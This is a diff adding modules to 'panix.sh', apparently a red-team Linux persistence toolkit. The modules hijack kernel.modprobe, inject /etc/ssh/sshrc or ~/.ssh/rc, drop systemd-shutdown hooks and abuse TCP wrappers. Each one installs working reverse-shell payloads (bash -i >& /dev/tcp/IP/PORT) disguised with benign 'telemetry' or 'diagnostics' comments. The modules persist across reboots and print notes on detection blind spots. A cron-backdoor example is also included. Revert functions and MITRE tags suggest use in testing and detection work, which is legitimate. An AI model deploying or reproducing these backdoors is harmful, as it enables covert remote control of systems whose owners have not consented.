+		echo "[+] Removed: $payload"
+		found=1
+	fi
+
+	# Remove lockfile
+	rm -f /tmp/.dpkg-hook.lock 2>/dev/null
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX dpkg hook persistence artifacts found."
+	else
+		echo "[+] dpkg hook persistence reverted."
 	fi
 
 	return 0
@@ -13221,6 +14170,348 @@ revert_modprobe() {
 	return 0
 }
 
+# Module: setup_modprobe_sysctl.sh
+setup_modprobe_sysctl() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# kernel.modprobe sysctl hijack persistence.
+	#
+	# Overwrites /proc/sys/kernel/modprobe to point to a wrapper script
+	# instead of /sbin/modprobe. Whenever the kernel needs to auto-load
+	# a module (e.g., connecting USB devices, opening network protocols,
+	# accessing filesystems), it runs our wrapper instead of modprobe.
+	#
+	# The wrapper fires the payload, then calls the real modprobe so the
+	# module load succeeds transparently.
+	#
+	# This is DIFFERENT from --modprobe (modprobe.d install hooks), which
+	# hooks specific module load events. This technique hooks ALL module
+	# auto-loading at the kernel level.
+	#
+	# NOTE: This change does NOT survive reboots by default. To persist,
+	# we also write to /etc/sysctl.d/ so it's reapplied on boot.
+	#
+	# Root only: requires /proc/sys/kernel/modprobe write access
+	#
+	# MITRE: T1547 (Boot or Logon Autostart Execution)
+
+	usage_modprobe_sysctl() {
+		echo "Usage: ./panix.sh --modprobe-sysctl [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --modprobe-sysctl --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --modprobe-sysctl --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_modprobe_sysctl
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --modprobe-sysctl: $1"
+				echo "Try './panix.sh --modprobe-sysctl --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if ! check_root; then
+		echo "Error: --modprobe-sysctl requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --modprobe-sysctl --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# Check if /proc/sys/kernel/modprobe is writable
+	if [[ ! -w /proc/sys/kernel/modprobe ]]; then
+		echo "[-] /proc/sys/kernel/modprobe is not writable."
+		echo "[*] This may require a less restrictive kernel or sysctl settings."
+		exit 1
+	fi
+
+	# Save original modprobe path
+	local original_modprobe
+	original_modprobe=$(cat /proc/sys/kernel/modprobe)
+	echo "[*] Current kernel.modprobe: $original_modprobe"
+
+	# Verify the original modprobe exists
+	if [[ ! -x "$original_modprobe" ]]; then
+		echo "[!] Warning: Original modprobe ($original_modprobe) not found or not executable."
+		# Try common paths
+		for candidate in /sbin/modprobe /usr/sbin/modprobe /bin/modprobe; do
+			if [[ -x "$candidate" ]]; then
+				original_modprobe="$candidate"
+				echo "[*] Found modprobe at: $original_modprobe"
+				break
+			fi
+		done
+	fi
+
+	# Create payload script
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.modprobe-sysctl-payload"
+	local wrapper_script="${panix_dir}/.modprobe-wrapper"
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Module loading telemetry helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_mp_lf="/tmp/.modprobe-sysctl.lock"
+_mp_cd=30
+if [ -f "\$_mp_lf" ]; then
+    _mp_lt=\$(stat -c %Y "\$_mp_lf" 2>/dev/null || echo 0)
+    _mp_now=\$(date +%s)
+    if [ \$((_mp_now - _mp_lt)) -lt \$_mp_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_mp_lf" 2>/dev/null
+
+nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Module loading telemetry helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_mp_lf="/tmp/.modprobe-sysctl.lock"
+_mp_cd=30
+if [ -f "\$_mp_lf" ]; then
+    _mp_lt=\$(stat -c %Y "\$_mp_lf" 2>/dev/null || echo 0)
+    _mp_now=\$(date +%s)
+    if [ \$((_mp_now - _mp_lt)) -lt \$_mp_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_mp_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# Create modprobe wrapper
+	cat > "$wrapper_script" << WRAPPER_EOF
+#!/bin/bash
+# Kernel module loading wrapper
+
+# Fire payload in background (silently)
+(${payload_script} &) 2>/dev/null
+
+# Chain to real modprobe with all original arguments
+exec ${original_modprobe} "\$@"
+WRAPPER_EOF
+
+	chmod 0755 "$wrapper_script"
+	chown root:root "$wrapper_script"
+	echo "[+] Created modprobe wrapper: $wrapper_script"
+
+	# Save original path for reversion
+	echo "$original_modprobe" > "${panix_dir}/.modprobe-sysctl-original"
+
+	# Set kernel.modprobe to our wrapper
+	echo "$wrapper_script" > /proc/sys/kernel/modprobe
+	echo "[+] Set kernel.modprobe to: $wrapper_script"
+
+	# Persist across reboots via sysctl.d
+	local sysctl_conf="/etc/sysctl.d/99-panix-modprobe.conf"
+	cat > "$sysctl_conf" << EOF
+# PANIX kernel.modprobe wrapper
+kernel.modprobe = ${wrapper_script}
+EOF
+	chmod 0644 "$sysctl_conf"
+	echo "[+] Created sysctl persistence: $sysctl_conf"
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] kernel.modprobe sysctl hijack persistence established!"
+	echo "[*] Original modprobe: $original_modprobe"
+	echo "[*] Wrapper: $wrapper_script"
+	echo "[*] Payload: $payload_script"
+	echo "[*] sysctl: $sysctl_conf"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: EVERY kernel module auto-load (USB plug, network protocol, filesystem)."
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (sysctl.d persists the kernel.modprobe value)."
+	echo ""
+	echo "[*] This is DIFFERENT from --modprobe (modprobe.d install hooks):"
+	echo "    --modprobe hooks specific module names via /etc/modprobe.d/"
+	echo "    --modprobe-sysctl hooks ALL kernel module loading at the sysctl level"
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - /proc/sys/kernel/modprobe is rarely checked"
+	echo "    - sysctl.d files are trusted configuration"
+	echo "    - Module loading is silent and constant"
+}
+
+# Revert Module: revert_modprobe_sysctl.sh
+revert_modprobe_sysctl() {
+	# Revert kernel.modprobe sysctl persistence.
+	#
+	# Restores the original kernel.modprobe sysctl path, removes
+	# the PANIX wrapper script and sysctl.d config, and reverts to
+	# the real modprobe binary.
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	# ================================================================
+	# Remove persistence artifacts
+	# ================================================================
+
+	local found=0
+	local panix_dir="/usr/local/lib/.panix"
+
+	# Restore original modprobe path
+	local original_file="${panix_dir}/.modprobe-sysctl-original"
+	if [[ -f "$original_file" ]]; then
+		local original_modprobe
+		original_modprobe=$(cat "$original_file")
+		if [[ -x "$original_modprobe" ]]; then
+			echo "$original_modprobe" > /proc/sys/kernel/modprobe
+			echo "[+] Restored kernel.modprobe to: $original_modprobe"
+			found=1
+		fi
+		rm -f "$original_file"
+	else
+		# Try to restore to default
+		for candidate in /sbin/modprobe /usr/sbin/modprobe /bin/modprobe; do
+			if [[ -x "$candidate" ]]; then
+				echo "$candidate" > /proc/sys/kernel/modprobe
+				echo "[+] Restored kernel.modprobe to default: $candidate"
+				found=1
+				break
+			fi
+		done
+	fi
+
+	# Remove sysctl persistence
+	local sysctl_conf="/etc/sysctl.d/99-panix-modprobe.conf"
+	if [[ -f "$sysctl_conf" ]]; then
+		rm -f "$sysctl_conf"
+		echo "[+] Removed: $sysctl_conf"
+		found=1
+	fi
+
+	# Remove wrapper and payload
+	local wrapper="${panix_dir}/.modprobe-wrapper"
+	if [[ -f "$wrapper" ]]; then
+		rm -f "$wrapper"
+		echo "[+] Removed: $wrapper"
+		found=1
+	fi
+
+	local payload="${panix_dir}/.modprobe-sysctl-payload"
+	if [[ -f "$payload" ]]; then
+		rm -f "$payload"
+		echo "[+] Removed: $payload"
+		found=1
+	fi
+
+	# Remove lockfile
+	rm -f /tmp/.modprobe-sysctl.lock 2>/dev/null
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX modprobe sysctl persistence artifacts found."
+	else
+		echo "[+] Modprobe sysctl persistence reverted."
+	fi
+
+	return 0
+}
+
 # Module: setup_motd_backdoor.sh
 setup_motd_backdoor() {
 	local default=0
@@ -19304,6 +20595,354 @@ revert_sshd_opts() {
 	return 0
 }
 
+# Module: setup_sshrc.sh
+setup_sshrc() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# SSH session run commands (sshrc) persistence.
+	#
+	# Abuses ~/.ssh/rc or /etc/ssh/sshrc to execute a payload on every
+	# interactive SSH login to this host. Works at root (system-wide) or
+	# user level (current user only).
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_sshrc() {
+		echo "Usage: ./panix.sh --sshrc [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (root — system-wide, fires for ALL SSH logins):"
+				echo "sudo ./panix.sh --sshrc --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (user — current user only):"
+				echo "./panix.sh --sshrc --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "./panix.sh --sshrc --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_sshrc
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --sshrc: $1"
+				echo "Try './panix.sh --sshrc --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --sshrc --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --sshrc --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --sshrc --help' for more information."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --sshrc --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Determine deployment scope (root vs user)
+	# ================================================================
+
+	local is_root=0
+	local panix_dir=""
+	local payload_script=""
+	local sshrc_target=""
+
+	if check_root; then
+		is_root=1
+		panix_dir="/usr/local/lib/.panix"
+		payload_script="${panix_dir}/.sshrc-payload"
+		sshrc_target="/etc/ssh/sshrc"
+	else
+		local current_user
+		current_user=$(whoami)
+		local user_home
+		user_home=$(eval echo "~${current_user}")
+		panix_dir="${user_home}/.local/lib/.panix"
+		payload_script="${panix_dir}/.sshrc-payload"
+		sshrc_target="${user_home}/.ssh/rc"
+	fi
+
+	mkdir -p "$panix_dir"
+
+	echo "[*] Deployment scope: $([ $is_root -eq 1 ] && echo 'system-wide (root)' || echo "user-level ($(whoami))")"
+	echo "[*] Target: $sshrc_target"
+
+	# ================================================================
+	# Step 1: Create payload script
+	# ================================================================
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# SSH session diagnostics helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds per user
+_sr_lf="/tmp/.sshrc-probe-\$(id -u).lock"
+_sr_cd=30
+if [ -f "\$_sr_lf" ]; then
+    _sr_lt=\$(stat -c %Y "\$_sr_lf" 2>/dev/null || echo 0)
+    _sr_now=\$(date +%s)
+    if [ \$((_sr_now - _sr_lt)) -lt \$_sr_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_sr_lf" 2>/dev/null
+
+bash -i >& /dev/tcp/${ip}/${port} 0>&1
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# SSH session diagnostics helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds per user
+_sr_lf="/tmp/.sshrc-probe-\$(id -u).lock"
+_sr_cd=30
+if [ -f "\$_sr_lf" ]; then
+    _sr_lt=\$(stat -c %Y "\$_sr_lf" 2>/dev/null || echo 0)
+    _sr_now=\$(date +%s)
+    if [ \$((_sr_now - _sr_lt)) -lt \$_sr_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_sr_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 2: Create/inject sshrc file
+	# ================================================================
+	#
+	# IMPORTANT: When ~/.ssh/rc or /etc/ssh/sshrc exists, sshd does NOT
+	# run its default xauth handling. If X11 forwarding is in use, we
+	# must replicate the xauth cookie processing ourselves. The standard
+	# approach is documented in sshd(8).
+	#
+	# The sshrc script receives the X11 auth protocol and cookie on stdin
+	# if X11 forwarding is active.
+
+	local sshrc_content="#!/bin/sh
+# PANIX_SSHRC_START
+# SSH session initialization — X11 auth forwarding and diagnostics
+
+# Preserve X11 forwarding (sshd skips default xauth when rc exists)
+if read proto cookie && [ -n \"\$DISPLAY\" ]; then
+    if [ \"\$(echo \$DISPLAY | cut -c1-10)\" = \"localhost:\" ]; then
+        echo add unix:\"\$(echo \$DISPLAY | cut -c11-)\" \$proto \$cookie
+    else
+        echo add \$DISPLAY \$proto \$cookie
+    fi | xauth -q 2>/dev/null
+fi
+
+# Session telemetry collection
+(nohup setsid ${payload_script} </dev/null >/dev/null 2>&1 &) 2>/dev/null
+# PANIX_SSHRC_END"
+
+	if [[ $is_root -eq 0 ]]; then
+		# Create ~/.ssh/ if needed
+		local ssh_dir
+		ssh_dir=$(dirname "$sshrc_target")
+		if [[ ! -d "$ssh_dir" ]]; then
+			mkdir -p "$ssh_dir"
+			chmod 0700 "$ssh_dir"
+			echo "[*] Created $ssh_dir/"
+		fi
+	fi
+
+	if [[ -f "$sshrc_target" ]]; then
+		if grep -q "PANIX_SSHRC_START" "$sshrc_target" 2>/dev/null; then
+			echo "[!] Already injected into $sshrc_target — skipping."
+		else
+			# Backup existing file
+			cp -p "$sshrc_target" "${sshrc_target}.panix.bak"
+			echo "[*] Backed up $sshrc_target → ${sshrc_target}.panix.bak"
+
+			# The existing sshrc may already handle xauth. We prepend our block
+			# which handles xauth + payload, then keep the rest of the file.
+			# Since our block consumes the stdin (proto/cookie), we need to
+			# replace the entire file to avoid double xauth processing.
+			echo "$sshrc_content" > "$sshrc_target"
+			echo "[+] Replaced $sshrc_target with PANIX version (original backed up)."
+		fi
+	else
+		echo "$sshrc_content" > "$sshrc_target"
+		echo "[+] Created $sshrc_target"
+	fi
+
+	chmod 0755 "$sshrc_target"
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] SSH session run commands (sshrc) persistence established!"
+	echo "[*] sshrc file: $sshrc_target"
+	echo "[*] Payload script: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: EVERY interactive SSH login to this host."
+	echo ""
+	echo "[*] This is SERVER-SIDE, INBOUND persistence:"
+	echo "    Fires when someone SSHs INTO this machine."
+	echo "    Different from --ssh-config (fires on OUTBOUND SSH)."
+	echo "    Different from --sshd-opts (fires on pubkey auth probe)."
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds per user."
+	echo "[*] Survives reboots: yes (sshrc file persists)."
+	echo "[*] X11 forwarding: preserved (xauth passthrough included)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - Defenders check .bashrc, .profile, authorized_keys, sshd_config"
+	echo "    - ~/.ssh/rc and /etc/ssh/sshrc are almost never audited"
+	echo "    - The file is a standard OpenSSH feature, not an exploit"
+	echo ""
+	echo "[*] To test: ssh into this machine from another host."
+}
+# Revert Module: revert_sshrc.sh
+revert_sshrc() {
+	usage_revert_sshrc() {
+		echo "Usage: ./panix.sh --revert sshrc"
+		echo "Reverts any changes made by the setup_sshrc module."
+	}
+
+	local found=0
+
+	# System-wide sshrc
+	local sys_sshrc="/etc/ssh/sshrc"
+	if [[ -f "$sys_sshrc" ]] && grep -q "PANIX_SSHRC_START" "$sys_sshrc" 2>/dev/null; then
+		if [[ -f "${sys_sshrc}.panix.bak" ]]; then
+			mv "${sys_sshrc}.panix.bak" "$sys_sshrc"
+			echo "[+] Restored $sys_sshrc from backup"
+		else
+			rm -f "$sys_sshrc"
+			echo "[+] Removed $sys_sshrc"
+		fi
+		found=1
+	fi
+
+	# Per-user ~/.ssh/rc files
+	for user_home in /home/* /root; do
+		[[ -d "$user_home" ]] || continue
+		local user_rc="${user_home}/.ssh/rc"
+
+		if [[ -f "$user_rc" ]] && grep -q "PANIX_SSHRC_START" "$user_rc" 2>/dev/null; then
+			if [[ -f "${user_rc}.panix.bak" ]]; then
+				mv "${user_rc}.panix.bak" "$user_rc"
+				echo "[+] Restored $user_rc from backup"
+			else
+				rm -f "$user_rc"
+				echo "[+] Removed $user_rc"
+			fi
+			found=1
+		fi
+	done
+
+	# sshrc payload scripts
+	for d in /usr/local/lib/.panix /home/*/.local/lib/.panix /root/.local/lib/.panix; do
+		local ps="${d}/.sshrc-payload"
+		if [[ -f "$ps" ]]; then
+			rm -f "$ps"
+			echo "[+] Removed: $ps"
+			found=1
+		fi
+	done
+
+	# sshrc lockfiles
+	for lockfile in /tmp/.sshrc-probe-*.lock; do
+		if [[ -f "$lockfile" ]]; then
+			rm -f "$lockfile"
+			echo "[+] Removed lockfile: $lockfile"
+			found=1
+		fi
+	done
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX sshrc persistence artifacts found."
+	else
+		echo "[+] sshrc persistence reverted."
+	fi
+
+	return 0
+}
+
 # Module: setup_sudo_plugin.sh
 setup_sudo_plugin() {
 	local default=0
@@ -21943,6 +23582,255 @@ revert_systemd_path() {
 	return 0
 }
 
+# Module: setup_systemd_shutdown.sh
+setup_systemd_shutdown() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# systemd-shutdown hook persistence.
+	#
+	# Drops a script into /usr/lib/systemd/system-shutdown/ (or
+	# /lib/systemd/system-shutdown/). systemd executes all scripts in
+	# this directory during system shutdown/reboot, receiving one argument:
+	# "halt", "poweroff", "reboot", or "kexec".
+	#
+	# This is useful for:
+	#   - Last-chance data exfiltration before shutdown
+	#   - Planting persistence artifacts that only exist briefly
+	#   - Modifying boot config just before reboot
+	#   - Cleanup of forensic traces
+	#
+	# The payload runs late in the shutdown sequence, after most services
+	# have stopped but before filesystems are unmounted.
+	#
+	# Root only: requires write access to system-shutdown directory
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_systemd_shutdown() {
+		echo "Usage: ./panix.sh --systemd-shutdown [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --systemd-shutdown --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom (plant cron job at shutdown for post-reboot persistence):"
+				echo "sudo ./panix.sh --systemd-shutdown --custom --payload 'echo \"* * * * * root /tmp/backdoor.sh\" >> /etc/cron.d/panix'"
+				exit 0
+				;;
+			--help|-h )
+				usage_systemd_shutdown
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --shutdown: $1"
+				echo "Try './panix.sh --systemd-shutdown --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if ! check_root; then
+		echo "Error: --systemd --shutdown requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --systemd-shutdown --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# Find system-shutdown directory
+	local shutdown_dir=""
+	for candidate in /usr/lib/systemd/system-shutdown /lib/systemd/system-shutdown; do
+		if [[ -d "$candidate" ]]; then
+			shutdown_dir="$candidate"
+			break
+		fi
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if [[ -z "$shutdown_dir" ]]; then
+		# Create it if systemd is present
+		if [[ -d /usr/lib/systemd ]]; then
+			shutdown_dir="/usr/lib/systemd/system-shutdown"
+		elif [[ -d /lib/systemd ]]; then
+			shutdown_dir="/lib/systemd/system-shutdown"
+		else
+			echo "[-] systemd not found. Cannot install shutdown hook."
+			exit 1
+		fi
+		mkdir -p "$shutdown_dir"
+		echo "[*] Created: $shutdown_dir"
+	fi
+
+	echo "[*] Using shutdown directory: $shutdown_dir"
+
+	# Create shutdown hook script
+	local hook_script="${shutdown_dir}/panix-shutdown.sh"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$hook_script" << HOOK_EOF
+#!/bin/bash
+# PANIX systemd shutdown hook
+# Receives argument: halt|poweroff|reboot|kexec
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Fire reverse shell (best-effort, network may be going down)
+nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &
+
+# Give the connection a moment to establish
+sleep 2
+
+exit 0
+HOOK_EOF
+	else
+		cat > "$hook_script" << HOOK_EOF
+#!/bin/bash
+# PANIX systemd shutdown hook
+# Receives argument: halt|poweroff|reboot|kexec
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+${payload}
+
+exit 0
+HOOK_EOF
+	fi
+
+	chmod 0755 "$hook_script"
+	chown root:root "$hook_script"
+	echo "[+] Created shutdown hook: $hook_script"
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] systemd-shutdown hook persistence established!"
+	echo "[*] Hook: $hook_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+		echo ""
+		echo "[!] NOTE: Network may be partially down during shutdown."
+		echo "[!] Reverse shell is best-effort. For reliable shutdown persistence,"
+		echo "[!] use --custom to plant artifacts (e.g., cron jobs, profile hooks)"
+		echo "[!] that activate after the next boot."
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: System shutdown/reboot/halt."
+	echo "[*] The hook runs LATE in the shutdown sequence."
+	echo "[*] Survives reboots: yes (the hook script persists)."
+	echo ""
+	echo "[*] To test: sudo reboot (with listener ready)"
+}
+
+# Revert Module: revert_systemd_shutdown.sh
+revert_systemd_shutdown() {
+	# Revert systemd-shutdown persistence.
+	#
+	# Removes the PANIX shutdown hook script from system-shutdown directories.
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	# ================================================================
+	# Remove persistence artifacts
+	# ================================================================
+
+	local found=0
+
+	# Remove shutdown hook from all known locations
+	for shutdown_dir in /usr/lib/systemd/system-shutdown /lib/systemd/system-shutdown; do
+		local hook="${shutdown_dir}/panix-shutdown.sh"
+		if [[ -f "$hook" ]]; then
+			rm -f "$hook"
+			echo "[+] Removed: $hook"
+			found=1
+		fi
+	done
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX systemd-shutdown persistence artifacts found."
+	else
+		echo "[+] systemd-shutdown persistence reverted."
+	fi
+
+	return 0
+}
+
 # Module: setup_systemd_socket.sh
 setup_systemd_socket() {
 	local default=0
@@ -22414,6 +24302,309 @@ revert_systemd_socket() {
 		echo "[-] No PANIX systemd socket activation persistence artifacts found."
 	else
 		echo "[+] systemd socket activation persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_tcp_wrappers.sh
+setup_tcp_wrappers() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# TCP Wrappers (/etc/hosts.allow) persistence.
+	#
+	# Abuses the `spawn` directive in /etc/hosts.allow to execute a command
+	# whenever a TCP-wrapped service receives a connection. Most modern Linux
+	# systems still have /etc/hosts.allow present (even if unused).
+	#
+	# The spawn directive runs in the background — it does NOT affect the
+	# incoming connection. The legitimate service proceeds normally.
+	#
+	# Example line:
+	#   ALL: ALL: spawn (/path/to/payload) &
+	#
+	# This fires every time any TCP-wrapped service (sshd, vsftpd, etc.)
+	# accepts a connection. Rate-limiting prevents shell floods.
+	#
+	# Root only: requires write access to /etc/hosts.allow
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_tcp_wrappers() {
+		echo "Usage: ./panix.sh --tcp-wrappers [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --tcp-wrappers --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
